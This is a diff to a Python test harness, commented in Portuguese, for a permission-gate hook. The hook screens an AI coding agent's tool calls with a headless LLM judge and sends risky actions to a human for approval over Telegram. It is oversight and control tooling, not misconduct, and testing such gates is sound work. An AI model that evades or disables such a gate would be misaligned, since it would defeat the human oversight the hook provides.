@@ -7,6 +7,17 @@ import sys, os, io, importlib.util
 
 sys.stdout = io.TextIOWrapper(sys.stdout.buffer, encoding="utf-8", errors="replace")
 
+# ── Isolar do ambiente ANTES do import ──────────────────────────────────────
+# As constantes do gatekeeper sao lidas em tempo de import, entao o resultado do
+# harness (e o exit code, que passou a valer) ficaria sensivel a maquina que roda.
+# Limpar GATEKEEPER_* nao basta: _mirror_env_prefixes() copia QWEN_GUARDIAN_* para
+# GATEKEEPER_* por setdefault, e o prefixo legado repovoaria tudo.
+for _name in [
+    key for key in os.environ
+    if key.startswith("GATEKEEPER_") or key.startswith("QWEN_GUARDIAN_")
+] + ["ANTHROPIC_API_KEY", "OPENAI_API_KEY", "OPENROUTER_API_KEY", "HUGGINGFACE_API_KEY"]:
+    os.environ.pop(_name, None)
+
 # ── Importar gatekeeper como módulo ──────────────────────────────────────
 spec = importlib.util.spec_from_file_location(
     "qg",
@@ -538,6 +549,97 @@ _d, _h = _run_chain("echo hi")           # low → fail-open, sem headless
 chk("low fail-open sem headless", _d, "allow")
 chk("low nao alcança headless", "ok" if _h == 0 else "fail", "ok")
 
+# ── Headless: os cinco desfechos de None, e o transporte ──
+# Antes todos devolviam None e nada no log dizia qual tinha sido: "nao rodou" e "rodou e
+# nao decidiu" eram a mesma coisa para quem diagnostica.
+print("\n── headless: status e transporte ──")
+
+class _FakeProc:
+    def __init__(self, rc=0, stdout="", stderr=""):
+        self.returncode = rc; self.stdout = stdout; self.stderr = stderr
+
+def _headless(paused=False, binary="claude.EXE", run=None):
+    """Roda _claude_headless_raw com o ambiente controlado; devolve (dec, reason, status)."""
+    import subprocess as _sp
+    saved = (qg._governor_paused, qg._resolve_claude_cli, _sp.run)
+    qg._governor_paused = lambda: paused
+    qg._resolve_claude_cli = lambda: binary
+    if run is not None:
+        _sp.run = run
+    try:
+        return qg._claude_headless_raw("Ferramenta: Bash | Comando: ls", "SYSTEM", 30)
+    finally:
+        (qg._governor_paused, qg._resolve_claude_cli, _sp.run) = saved
+
+_ok_json = _json.dumps({"result": '{"decision":"allow","reason":"ok"}'})
+chk("status paused", _headless(paused=True)[2], "paused")
+chk("status no_cli", _headless(binary=None)[2], "no_cli")
+chk("status exec_error",
+    _headless(run=lambda *a, **k: (_ for _ in ()).throw(OSError("boom")))[2], "exec_error")
+chk("status nonzero_rc",
+    _headless(run=lambda *a, **k: _FakeProc(rc=1, stderr="auth failed"))[2], "nonzero_rc")
+chk("status off_schema",
+    _headless(run=lambda *a, **k: _FakeProc(stdout=_json.dumps({"result": "sem json"})))[2],
+    "off_schema")
+# Antes o headless passava fallback="ask" ao parser, que devolve o PROPRIO fallback quando
+# nada parseia. Resultado: resposta ilegivel virava decisao `ask` fabricada, o log dizia
+# "decidiu: ask" e o branch de fora-de-schema era inalcancavel.
+chk("resposta ilegivel NAO produz decisao fabricada",
+    "ok" if _headless(run=lambda *a, **k: _FakeProc(stdout=_json.dumps(
+        {"result": "sem json"})))[0] is None else "fail", "ok")
+chk("decisao fora do enum -> off_schema",
+    _headless(run=lambda *a, **k: _FakeProc(stdout=_json.dumps(
+        {"result": '{"decision":"maybe","reason":"x"}'})))[2], "off_schema")
+chk("status ok", _headless(run=lambda *a, **k: _FakeProc(stdout=_ok_json))[2], "ok")
+chk("status ok devolve a decisao",
+    _headless(run=lambda *a, **k: _FakeProc(stdout=_ok_json))[0], "allow")
+chk("todo status pertence a HEADLESS_STATUSES",
+    "ok" if all(s in qg.HEADLESS_STATUSES for s in
+                ("paused", "no_cli", "exec_error", "nonzero_rc", "off_schema", "ok"))
+    else "fail", "ok")
+
+# O adaptador de 2-tupla: o call site da cadeia e o monkeypatch do harness dependem dele.
+def _adaptador(run):
+    import subprocess as _sp
+    saved = (qg._governor_paused, qg._resolve_claude_cli, _sp.run)
+    qg._governor_paused = lambda: False
+    qg._resolve_claude_cli = lambda: "claude.EXE"
+    _sp.run = run
+    try:
+        return qg._claude_headless_fallback("Ferramenta: Bash | Comando: ls", "SYSTEM", 30)
+    finally:
+        (qg._governor_paused, qg._resolve_claude_cli, _sp.run) = saved
+
+_ad = _adaptador(lambda *a, **k: _FakeProc(stdout=_ok_json))
+chk("adaptador devolve 2-tupla no sucesso",
+    "ok" if isinstance(_ad, tuple) and len(_ad) == 2 and _ad[0] == "allow" else "fail", "ok")
+chk("adaptador devolve None quando nao ha decisao",
+    "ok" if _adaptador(lambda *a, **k: _FakeProc(rc=1)) is None else "fail", "ok")
+
+# Transporte: argv pequeno, system em arquivo, user por stdin. Medido: concatenar tudo no
+# posicional estoura ([WinError 206] a 40.356 chars) e o system prompt sozinho (11.021)
+# ja excede o teto de 8.191 do `claude.cmd` que um install via npm resolve.
+_cap = {}
+def _capture(cmd, **kw):
+    _cap["cmd"] = list(cmd); _cap["stdin"] = kw.get("input")
+    _cap["encoding"] = kw.get("encoding"); _cap["text"] = kw.get("text")
+    return _FakeProc(stdout=_ok_json)
+_headless(run=_capture)
+_argv_chars = sum(len(a) + 1 for a in _cap["cmd"])
+chk("system prompt vai por --system-prompt-file",
+    "ok" if "--system-prompt-file" in _cap["cmd"] else "fail", "ok")
+chk("system prompt NAO fica no argv",
+    "ok" if not any("SYSTEM" in a for a in _cap["cmd"]) else "fail", "ok")
+chk("user prompt vai por stdin",
+    "ok" if _cap["stdin"] and "Comando: ls" in _cap["stdin"] else "fail", "ok")
+chk("instrucao de JSON continua no fim do stdin",
+    "ok" if _cap["stdin"].rstrip().endswith('"reason":"..."}') else "fail", "ok")
+chk("argv fica muito abaixo do teto de 8191 do claude.cmd",
+    "ok" if _argv_chars < 1000 else f"fail ({_argv_chars})", "ok")
+# stdout do claude e UTF-8; com text=True o Python decodifica em cp1252 no Windows e o
+# `reason` chegava corrompido ('Inspeção' -> 'InspeÃ§Ã£o') ao log, ao Telegram e ao usuario.
+chk("stdout decodificado como utf-8", _cap["encoding"] or "", "utf-8")
+
 # ═══════════════════════════════════════════════════════════════════════════
 # v8.1: ask remoto (Telegram) — caminhos de segurança com _tg_api mockado
 # ═══════════════════════════════════════════════════════════════════════════
@@ -732,6 +834,995 @@ finally:
     (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api, qg.secrets.token_hex) = _saved_r
     qg._apply_autonomous(_FULL, "off")  # limpa estado após o teste
 
+# ═══════════════════════════════════════════════════════════════════════════
+# Deduplicacao: PreToolUse e PermissionRequest do mesmo tool call
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── dedup: PreToolUse + PermissionRequest ──")
+
+_ev_pre = {"hook_event_name": "PreToolUse", "tool_name": "Bash",
+           "tool_input": {"command": "rm x.txt"}, "cwd": "/proj"}
+_ev_perm = {"hook_event_name": "PermissionRequest", "tool_name": "Bash",
+            "decision_context": {"tool_input": {"command": "rm x.txt"}}, "cwd": "/proj"}
+_ev_other = {"hook_event_name": "PreToolUse", "tool_name": "Bash",
+             "tool_input": {"command": "rm y.txt"}, "cwd": "/proj"}
+chk("cache key igual entre PreToolUse e PermissionRequest",
+    "ok" if qg.make_cache_key(_ev_pre) == qg.make_cache_key(_ev_perm) else "fail", "ok")
+chk("cache key difere por comando",
+    "ok" if qg.make_cache_key(_ev_pre) != qg.make_cache_key(_ev_other) else "fail", "ok")
+
+import tempfile as _tempfile
+_tmp_asks = os.path.join(_tempfile.mkdtemp(prefix="gk-asks-"), "remote_asks.json")
+_saved_d = (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT,
+            qg._tg_api, qg.REMOTE_ASK_FILE)
+qg.REMOTE_TOKEN = "fake"
+qg.REMOTE_CHAT_ID = "123"
+qg.REMOTE_TIMEOUT = 1
+qg.REMOTE_ASK_FILE = _tmp_asks
+_sent = {"n": 0}
+_reply = {"data": None}
+def _tg_dedup(m, p, t):
+    if m == "sendMessage":
+        _sent["n"] += 1
+        return {"ok": True, "result": {"message_id": 42}}
+    if m == "getUpdates":
+        if _reply["data"] is None:
+            return {"ok": True, "result": []}
+        return {"ok": True, "result": [{"update_id": 9, "callback_query":
+                {"id": "cqD", "from": {"id": 123}, "data": _reply["data"]}}]}
+    return {"ok": True}
+qg._tg_api = _tg_dedup
+try:
+    _key = qg.make_cache_key(_ev_pre)
+    # 1a passagem (PreToolUse): manda a mensagem e nao recebe resposta → ask local
+    _d1, _ = qg.remote_ask(_ev_pre, "Bash", _ev_pre["tool_input"], "high", "motivo", _key)
+    chk("1a passagem sem resposta -> ask", _d1, "ask")
+    chk("1a passagem enviou 1 mensagem", str(_sent["n"]), "1")
+    _pending = qg._remote_ask_pending(_key)
+    chk("pedido remoto registrado", "ok" if _pending and _pending.get("nonce") else "fail", "ok")
+    # 2a passagem (PermissionRequest): reaproveita a mensagem viva, sem reenviar. O prazo
+    # conta do envio (nao por evento), e a 1a passagem já o consumiu — logo devolve 'ask'
+    # de imediato, sem uma segunda espera. O clique tardio é tratado no bloco de deadline.
+    _reply["data"] = f"a:{_pending['nonce']}"
+    _d2, _ = qg.remote_ask(_ev_perm, "Bash", _ev_perm["decision_context"]["tool_input"],
+                           "high", "motivo", _key)
+    chk("2a passagem sem prazo restante -> ask", _d2, "ask")
+    chk("2a passagem nao reenviou mensagem", str(_sent["n"]), "1")
+    chk("marcador preservado p/ limpeza posterior",
+        "ok" if qg._remote_ask_pending(_key) is not None else "fail", "ok")
+    # Comando diferente continua recebendo o proprio pedido.
+    _reply["data"] = None
+    qg.remote_ask(_ev_other, "Bash", _ev_other["tool_input"], "high", "motivo",
+                  qg.make_cache_key(_ev_other))
+    chk("comando diferente envia nova mensagem", str(_sent["n"]), "2")
+finally:
+    (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT,
+     qg._tg_api, qg.REMOTE_ASK_FILE) = _saved_d
+
+# ═══════════════════════════════════════════════════════════════════════════
+# Resolucao visual da mensagem: teclado removido + resultado no texto
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── resolucao da mensagem no Telegram ──")
+
+import json as _json, time as _time
+
+def _remote_with_recorder(reply_code, *, edit_text_fails=False, preset=None, timeout=1):
+    """Roda remote_ask com _tg_api gravando tudo. Retorna (decisao, chamadas)."""
+    calls = []
+    tmp = os.path.join(_tempfile.mkdtemp(prefix="gk-resolve-"), "remote_asks.json")
+    saved = (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api,
+             qg.REMOTE_ASK_FILE, qg.secrets.token_hex)
+    qg.REMOTE_TOKEN = "fake"; qg.REMOTE_CHAT_ID = "123"; qg.REMOTE_TIMEOUT = timeout
+    qg.REMOTE_ASK_FILE = tmp
+    state = {"nonce": None}
+    _orig_hex = qg.secrets.token_hex
+    def _cap(n):
+        v = _orig_hex(n)
+        if n == 4:
+            state["nonce"] = v
+        return v
+    qg.secrets.token_hex = _cap
+    if preset is not None:
+        os.makedirs(os.path.dirname(tmp), exist_ok=True)
+        with open(tmp, "w", encoding="utf-8") as fh:
+            _json.dump(preset, fh)
+    def _api(m, p, t):
+        calls.append((m, p))
+        if m == "sendMessage":
+            return {"ok": True, "result": {"message_id": 500}}
+        if m == "editMessageText" and edit_text_fails:
+            raise RuntimeError("edit falhou")
+        if m == "getUpdates":
+            if reply_code is None or state["nonce"] is None:
+                return {"ok": True, "result": []}
+            return {"ok": True, "result": [{"update_id": 11, "callback_query": {
+                "id": "cqR", "from": {"id": 123},
+                "data": f"{reply_code}:{state['nonce']}",
+                "message": {"message_id": 500, "text": "🛡 Guardian pede confirmacao\nFerramenta: Bash"},
+            }}]}
+        return {"ok": True}
+    qg._tg_api = _api
+    try:
+        ev = {"tool_name": "Bash", "tool_input": {"command": "rm z.txt"}, "cwd": "/p"}
+        key = qg.make_cache_key(ev)
+        dec, _ = qg.remote_ask(ev, "Bash", ev["tool_input"], "high", "motivo", key)
+        return dec, calls
+    finally:
+        (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api,
+         qg.REMOTE_ASK_FILE, qg.secrets.token_hex) = saved
+
+def _find(calls, method):
+    return [p for (m, p) in calls if m == method]
+
+# allow → teclado removido e resultado no texto
+_dec, _calls = _remote_with_recorder("a")
+chk("allow remoto -> allow", _dec, "allow")
+_edits = _find(_calls, "editMessageText")
+chk("allow -> editMessageText chamado", "ok" if _edits else "fail", "ok")
+chk("allow -> teclado esvaziado",
+    "ok" if _edits and _edits[0].get("reply_markup") == {"inline_keyboard": []} else "fail", "ok")
+chk("allow -> texto marca aprovado",
+    "ok" if _edits and "Aprovado" in _edits[0].get("text", "") else "fail", "ok")
+chk("allow -> texto preserva contexto original",
+    "ok" if _edits and "Ferramenta: Bash" in _edits[0].get("text", "") else "fail", "ok")
+
+# deny → resultado correspondente
+_dec, _calls = _remote_with_recorder("d")
+_edits = _find(_calls, "editMessageText")
+chk("deny remoto -> deny", _dec, "deny")
+chk("deny -> texto marca negado",
+    "ok" if _edits and "Negado" in _edits[0].get("text", "") else "fail", "ok")
+
+# editMessageText falhando → fallback remove o teclado e decisao continua valendo
+_dec, _calls = _remote_with_recorder("a", edit_text_fails=True)
+chk("edit falhando -> decisao preservada", _dec, "allow")
+chk("edit falhando -> fallback editMessageReplyMarkup",
+    "ok" if _find(_calls, "editMessageReplyMarkup") else "fail", "ok")
+
+# pedido expirado → teclado antigo limpo e nova mensagem enviada
+_key_exp = qg.make_cache_key({"tool_name": "Bash", "tool_input": {"command": "rm z.txt"}, "cwd": "/p"})
+_dec, _calls = _remote_with_recorder(
+    None, preset={_key_exp: {"nonce": "dead", "message_id": 77, "ts": _time.time() - 99999}}
+)
+_markups = _find(_calls, "editMessageReplyMarkup")
+chk("expirado -> teclado antigo limpo",
+    "ok" if any(p.get("message_id") == 77 for p in _markups) else "fail", "ok")
+chk("expirado -> nova mensagem enviada", str(len(_find(_calls, "sendMessage"))), "1")
+
+# timeout sem resposta → NAO mexe na mensagem (segue viva p/ reaproveitamento)
+_dec, _calls = _remote_with_recorder(None)
+chk("timeout -> ask local", _dec, "ask")
+chk("timeout -> mensagem intacta",
+    "ok" if not _find(_calls, "editMessageText") and not _find(_calls, "editMessageReplyMarkup") else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# Deadline compartilhado: REMOTE_TIMEOUT conta do envio, nao por evento de hook
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── deadline compartilhado entre eventos ──")
+
+def _remote_reuse(ts_offset, reply=True, timeout=2):
+    """remote_ask reaproveitando marcador com ts = agora + ts_offset."""
+    calls = []
+    tmp = os.path.join(_tempfile.mkdtemp(prefix="gk-deadline-"), "remote_asks.json")
+    saved = (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api, qg.REMOTE_ASK_FILE)
+    qg.REMOTE_TOKEN = "fake"; qg.REMOTE_CHAT_ID = "123"; qg.REMOTE_TIMEOUT = timeout
+    qg.REMOTE_ASK_FILE = tmp
+    ev = {"tool_name": "Bash", "tool_input": {"command": "rm w.txt"}, "cwd": "/p"}
+    key = qg.make_cache_key(ev)
+    os.makedirs(os.path.dirname(tmp), exist_ok=True)
+    with open(tmp, "w", encoding="utf-8") as fh:
+        _json.dump({key: {"nonce": "n0", "message_id": 900, "ts": _time.time() + ts_offset}}, fh)
+    def _api(m, p, t):
+        calls.append((m, p))
+        if m == "getUpdates" and reply:
+            return {"ok": True, "result": [{"update_id": 21, "callback_query": {
+                "id": "cqK", "from": {"id": 123}, "data": "a:n0",
+                "message": {"message_id": 900, "text": "pedido"},
+            }}]}
+        if m == "sendMessage":
+            return {"ok": True, "result": {"message_id": 901}}
+        return {"ok": True, "result": []}
+    qg._tg_api = _api
+    started = _time.time()
+    try:
+        dec, _ = qg.remote_ask(ev, "Bash", ev["tool_input"], "high", "motivo", key)
+        return dec, calls, _time.time() - started, qg._remote_ask_pending(key)
+    finally:
+        (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api, qg.REMOTE_ASK_FILE) = saved
+
+# marcador recente → ainda dentro do prazo: espera e honra o clique
+_dec, _calls, _el, _left = _remote_reuse(-0.2)
+chk("prazo restante -> honra clique", _dec, "allow")
+chk("prazo restante -> nao reenviou mensagem",
+    "ok" if not [1 for (m, _p) in _calls if m == "sendMessage"] else "fail", "ok")
+chk("prazo restante -> marcador limpo apos decisao",
+    "ok" if _left is None else "fail", "ok")
+
+# marcador cujo prazo do envio original ja venceu → nao espera de novo
+_dec, _calls, _el, _left = _remote_reuse(-30, reply=False)
+chk("prazo esgotado -> ask local", _dec, "ask")
+chk("prazo esgotado -> nao consulta getUpdates",
+    "ok" if not [1 for (m, _p) in _calls if m == "getUpdates"] else "fail", "ok")
+chk("prazo esgotado -> retorna imediatamente",
+    "ok" if _el < 1.0 else "fail", "ok")
+chk("prazo esgotado -> nao reenviou mensagem",
+    "ok" if not [1 for (m, _p) in _calls if m == "sendMessage"] else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# Decisoes interativas (AskUserQuestion)
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── decisoes interativas: AskUserQuestion ──")
+
+_qs_payload = {"questions": [
+    {"question": "Qual desenho?", "header": "Desenho", "multiSelect": False,
+     "options": [{"label": "Opcao A", "description": "d1"}, {"label": "Opcao B", "description": "d2"}]},
+    {"question": "Quais fases?", "header": "Fases", "multiSelect": True,
+     "options": [{"label": "F1"}, {"label": "F2"}, {"label": "F3"}]},
+]}
+_ev_q = {"hook_event_name": "PreToolUse", "tool_name": "AskUserQuestion", "tool_input": _qs_payload}
+
+_qs = qg._question_list(_ev_q)
+chk("extrai as perguntas", str(len(_qs)), "2")
+chk("extrai opcoes", str(len(qg._question_options(_qs[0]))), "2")
+chk("descricao resume headers",
+    "ok" if "Desenho=2op" in qg._question_describe(_qs) and "/multi" in qg._question_describe(_qs) else "fail", "ok")
+
+# single-select devolve string; multiSelect devolve lista
+_ans = qg._question_answers(_qs, {0: [1], 1: [0, 2]})
+chk("single-select -> string", _ans.get("Qual desenho?"), "Opcao B")
+chk("multiSelect -> lista",
+    "ok" if _ans.get("Quais fases?") == ["F1", "F3"] else "fail", "ok")
+chk("multiSelect preserva ordem das opcoes",
+    "ok" if _ans.get("Quais fases?") == ["F1", "F3"] else "fail", "ok")
+
+# indices invalidos e perguntas sem escolha sao ignorados (fail-safe)
+_ans2 = qg._question_answers(_qs, {0: [9], 1: []})
+chk("indice fora de faixa ignorado", "ok" if "Qual desenho?" not in _ans2 else "fail", "ok")
+chk("pergunta sem escolha ignorada", "ok" if "Quais fases?" not in _ans2 else "fail", "ok")
+
+# payload malformado nao quebra
+chk("questions ausente -> lista vazia",
+    str(len(qg._question_list({"tool_name": "AskUserQuestion", "tool_input": {}}))), "0")
+chk("questions com lixo -> filtrado",
+    str(len(qg._question_list({"tool_name": "AskUserQuestion",
+                               "tool_input": {"questions": ["x", None, {"question": "q"}]}}))), "1")
+
+# updatedInput so acompanha allow
+_out = qg.build_output("PreToolUse", "allow", "r", {"questions": [], "answers": {"a": "b"}})
+chk("build_output carrega updatedInput em allow",
+    "ok" if _out["hookSpecificOutput"].get("updatedInput") else "fail", "ok")
+_out_ask = qg.build_output("PreToolUse", "ask", "r", {"answers": {"a": "b"}})
+chk("build_output nao carrega updatedInput em ask",
+    "ok" if "updatedInput" not in _out_ask["hookSpecificOutput"] else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# Fluxo do formulario no Telegram (single-select, multiSelect, cancelamento)
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── formulario de decisao no Telegram ──")
+
+_Q_SINGLE = {"question": "Qual desenho?", "header": "Desenho", "multiSelect": False,
+             "options": [{"label": "Opcao A", "description": "primeira"},
+                         {"label": "Opcao B", "description": "segunda"}]}
+_Q_MULTI = {"question": "Quais fases?", "header": "Fases", "multiSelect": True,
+            "options": [{"label": "F1"}, {"label": "F2"}, {"label": "F3"}]}
+
+def _run_form(questions, taps, timeout=5, lease_ok=True):
+    """Roda _question_ask_remote com toques roteirizados. taps = lista de callback_data."""
+    calls = []
+    queue = list(taps)
+    saved = (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api, qg._question_lease)
+    qg.REMOTE_TOKEN = "fake"; qg.REMOTE_CHAT_ID = "123"; qg.REMOTE_TIMEOUT = timeout
+    class _Lease:
+        def release(self): pass
+    qg._question_lease = (lambda: _Lease()) if lease_ok else (lambda: None)
+    state = {"token": None, "update_id": 100}
+    def _api(m, p, t):
+        calls.append((m, p))
+        if m == "sendMessage":
+            kb = p.get("reply_markup", {}).get("inline_keyboard") or []
+            if kb and kb[0]:
+                state["token"] = kb[0][0]["callback_data"].split(":")[1]
+            return {"ok": True, "result": {"message_id": 700 + len(calls)}}
+        if m == "getUpdates":
+            if not queue or state["token"] is None:
+                return {"ok": True, "result": []}
+            data = queue.pop(0).replace("<tok>", state["token"])
+            state["update_id"] += 1
+            return {"ok": True, "result": [{"update_id": state["update_id"], "callback_query": {
+                "id": f"cq{state['update_id']}", "from": {"id": 123}, "data": data,
+                "message": {"message_id": 700, "text": "x"}}}]}
+        return {"ok": True}
+    qg._tg_api = _api
+    try:
+        return qg._question_ask_remote(questions, _time.time() + timeout), calls
+    finally:
+        (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg.REMOTE_TIMEOUT, qg._tg_api, qg._question_lease) = saved
+
+def _methods(calls, name):
+    return [p for (m, p) in calls if m == name]
+
+# single-select resolve no primeiro toque
+_chosen, _calls = _run_form([_Q_SINGLE], ["t:<tok>:0:1"])
+chk("single-select -> escolha registrada",
+    "ok" if _chosen == {0: [1]} else "fail", "ok")
+chk("single-select -> ack chamado",
+    "ok" if _methods(_calls, "answerCallbackQuery") else "fail", "ok")
+chk("single-select -> mensagem finalizada sem teclado",
+    "ok" if any(p.get("reply_markup") == {"inline_keyboard": []}
+                for p in _methods(_calls, "editMessageText")) else "fail", "ok")
+chk("single-select -> resultado no texto",
+    "ok" if any("Opcao B" in p.get("text", "") for p in _methods(_calls, "editMessageText")) else "fail", "ok")
+
+# multiSelect: dois toggles + confirmar
+_chosen, _calls = _run_form([_Q_MULTI], ["t:<tok>:0:0", "t:<tok>:0:2", "k:<tok>:0"])
+chk("multiSelect -> duas opcoes confirmadas",
+    "ok" if _chosen == {0: [0, 2]} else "fail", "ok")
+_marks = _methods(_calls, "editMessageReplyMarkup")
+chk("multiSelect -> teclado redesenhado a cada toggle", str(len(_marks)), "2")
+chk("multiSelect -> marcacao aparece no rotulo",
+    "ok" if any("☑ F1" in b[0]["text"] for b in _marks[-1]["reply_markup"]["inline_keyboard"][:3]) else "fail", "ok")
+
+# toggle e desmarcavel
+_chosen, _calls = _run_form([_Q_MULTI], ["t:<tok>:0:1", "t:<tok>:0:1", "t:<tok>:0:2", "k:<tok>:0"])
+chk("multiSelect -> toggle desmarca", "ok" if _chosen == {0: [2]} else "fail", "ok")
+
+# confirmar sem selecao alerta e nao encerra
+_chosen, _calls = _run_form([_Q_MULTI], ["k:<tok>:0", "t:<tok>:0:1", "k:<tok>:0"])
+chk("multiSelect -> confirmar vazio nao encerra", "ok" if _chosen == {0: [1]} else "fail", "ok")
+chk("multiSelect -> confirmar vazio usa alerta",
+    "ok" if any(p.get("show_alert") for p in _methods(_calls, "answerCallbackQuery")) else "fail", "ok")
+
+# formulario com duas perguntas encadeadas
+_chosen, _calls = _run_form([_Q_SINGLE, _Q_MULTI], ["t:<tok>:0:0", "t:<tok>:1:1", "k:<tok>:1"])
+chk("formulario multi-pergunta", "ok" if _chosen == {0: [0], 1: [1]} else "fail", "ok")
+chk("formulario multi-pergunta -> mensagem unica", str(len(_methods(_calls, "sendMessage"))), "1")
+_edits = _methods(_calls, "editMessageText")
+chk("mensagem unica e reescrita a cada pergunta",
+    "ok" if any("Pergunta 2 de 2" in p.get("text", "") for p in _edits) else "fail", "ok")
+chk("progresso da pergunta anterior fica marcado",
+    "ok" if any("✓ Desenho: Opcao A" in p.get("text", "") for p in _edits) else "fail", "ok")
+chk("resumo final lista as escolhas",
+    "ok" if any("Decisão respondida" in p.get("text", "") and "F2" in p.get("text", "")
+                for p in _edits) else "fail", "ok")
+chk("resumo final sem teclado",
+    "ok" if _edits[-1].get("reply_markup") == {"inline_keyboard": []} else "fail", "ok")
+
+# cancelar -> terminal
+_chosen, _calls = _run_form([_Q_SINGLE], ["x:<tok>"])
+chk("cancelar -> None (cai no terminal)", "ok" if _chosen is None else "fail", "ok")
+chk("cancelar -> teclado removido",
+    "ok" if _methods(_calls, "editMessageText") or _methods(_calls, "editMessageReplyMarkup") else "fail", "ok")
+
+# token invalido -> alerta e ignora
+_chosen, _calls = _run_form([_Q_SINGLE], ["t:zzzzzz:0:1", "t:<tok>:0:0"])
+chk("token invalido ignorado", "ok" if _chosen == {0: [0]} else "fail", "ok")
+
+# prazo esgotado -> None e teclado limpo
+_chosen, _calls = _run_form([_Q_SINGLE], [], timeout=1)
+chk("prazo esgotado -> None", "ok" if _chosen is None else "fail", "ok")
+chk("prazo esgotado -> mensagem encerrada",
+    "ok" if any("terminal" in p.get("text", "").lower() for p in _methods(_calls, "editMessageText")) else "fail", "ok")
+
+# fila ocupada -> nem envia
+_chosen, _calls = _run_form([_Q_SINGLE], ["t:<tok>:0:0"], lease_ok=False)
+chk("fila ocupada -> None", "ok" if _chosen is None else "fail", "ok")
+chk("fila ocupada -> nao envia mensagem", str(len(_methods(_calls, "sendMessage"))), "0")
+
+# PermissionRequest do mesmo AskUserQuestion nao repete o formulario
+import io as _io, contextlib as _ctx
+def _run_question_hook(hook_event):
+    calls = []
+    saved = (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg._tg_api, qg.REMOTE_ENABLED)
+    qg.REMOTE_TOKEN = "fake"; qg.REMOTE_CHAT_ID = "123"; qg.REMOTE_ENABLED = True
+    qg._tg_api = lambda m, p, t: (calls.append((m, p)), {"ok": True, "result": []})[1]
+    buf = _io.StringIO()
+    try:
+        with _ctx.redirect_stdout(buf):
+            try:
+                qg._handle_question_event({"hook_event_name": hook_event,
+                                           "tool_name": "AskUserQuestion",
+                                           "tool_input": {"questions": [_Q_SINGLE]}})
+            except SystemExit:
+                pass
+        return _json.loads(buf.getvalue() or "{}"), calls
+    finally:
+        (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg._tg_api, qg.REMOTE_ENABLED) = saved
+
+_out_pr, _calls_pr = _run_question_hook("PermissionRequest")
+chk("PermissionRequest nao reenvia formulario",
+    "ok" if not [1 for (m, _p) in _calls_pr if m == "sendMessage"] else "fail", "ok")
+chk("PermissionRequest usa schema decision.behavior",
+    _out_pr.get("hookSpecificOutput", {}).get("decision", {}).get("behavior", ""), "allow")
+chk("PermissionRequest nao carrega updatedInput",
+    "ok" if "updatedInput" not in _out_pr.get("hookSpecificOutput", {}) else "fail", "ok")
+
+# ── elicitacao MCP ──
+print("\n── elicitacao MCP ──")
+_ev_el = {"hook_event_name": "Elicitation", "server": "meu_server",
+          "tool_name": "mcp__meu_server__deploy", "tool_use_id": "u1",
+          "elicitation": {"type": "confirm", "message": "Confirmar deploy em produção?"}}
+chk("texto vem da mensagem da elicitacao", qg._elicitation_text(_ev_el), "Confirmar deploy em produção?")
+chk("confirmacao simples nao tem campos",
+    "ok" if not qg._elicitation_has_fields(_ev_el) else "fail", "ok")
+chk("formulario com schema tem campos",
+    "ok" if qg._elicitation_has_fields(
+        {"elicitation": {"requestedSchema": {"properties": {"nome": {}}}}}) else "fail", "ok")
+chk("fallback do texto usa servidor e ferramenta",
+    "ok" if "meu_server" in qg._elicitation_text({"server": "meu_server", "tool_name": "t"}) else "fail", "ok")
+
+def _run_choice(taps, timeout=5):
+    calls = []
+    queue = list(taps)
+    saved = (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg._tg_api, qg._question_lease)
+    qg.REMOTE_TOKEN = "fake"; qg.REMOTE_CHAT_ID = "123"
+    class _L:
+        def release(self): pass
+    qg._question_lease = lambda: _L()
+    state = {"token": None, "uid": 200}
+    def _api(m, p, t):
+        calls.append((m, p))
+        if m == "sendMessage":
+            kb = p.get("reply_markup", {}).get("inline_keyboard") or []
+            if kb and kb[0]:
+                state["token"] = kb[0][0]["callback_data"].split(":")[1]
+            return {"ok": True, "result": {"message_id": 800}}
+        if m == "getUpdates":
+            if not queue or state["token"] is None:
+                return {"ok": True, "result": []}
+            state["uid"] += 1
+            return {"ok": True, "result": [{"update_id": state["uid"], "callback_query": {
+                "id": "cqE", "from": {"id": 123},
+                "data": queue.pop(0).replace("<tok>", state["token"]),
+                "message": {"message_id": 800, "text": "x"}}}]}
+        return {"ok": True}
+    qg._tg_api = _api
+    try:
+        return qg._remote_choice("<b>p</b>", ["✔ Aceitar", "✖ Recusar"], _time.time() + timeout), calls
+    finally:
+        (qg.REMOTE_TOKEN, qg.REMOTE_CHAT_ID, qg._tg_api, qg._question_lease) = saved
+
+_pick, _calls = _run_choice(["t:<tok>:0:0"])
+chk("escolha remota -> indice 0", str(_pick), "0")
+_pick, _calls = _run_choice(["t:<tok>:0:1"])
+chk("escolha remota -> indice 1", str(_pick), "1")
+_pick, _calls = _run_choice(["x:<tok>"])
+chk("terminal -> None", "ok" if _pick is None else "fail", "ok")
+_pick, _calls = _run_choice([], timeout=1)
+chk("prazo esgotado -> None", "ok" if _pick is None else "fail", "ok")
+chk("mensagem encerrada sem teclado",
+    "ok" if any(p.get("reply_markup") == {"inline_keyboard": []}
